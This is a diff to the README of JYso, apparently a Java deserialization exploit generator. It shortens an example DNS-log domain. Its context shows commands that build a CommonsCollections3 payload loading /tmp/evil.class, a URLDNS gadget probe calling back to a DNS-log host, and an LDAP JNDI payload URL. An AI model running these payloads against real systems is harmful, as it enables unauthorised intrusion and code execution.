@@ -585,12 +585,12 @@ java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 - common：探测不常在黑名单中的 CommonsBeanutils2/C3P0/AspectJWeaver/bsh/winlinux；
 - 指定类：使用对应链中的关键字 CommonsCollections24:xxxx.dns.log 。
 
-示例：`all:xxxxxx.dns.log`
+示例：`all:xxx.dns.log`
+
 
 ```shell
-java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxxxxx.dns.log'
+java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxx.dns.log'
 ```
-
 ```java
 ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:xxxxxx.dns.log])
 ```
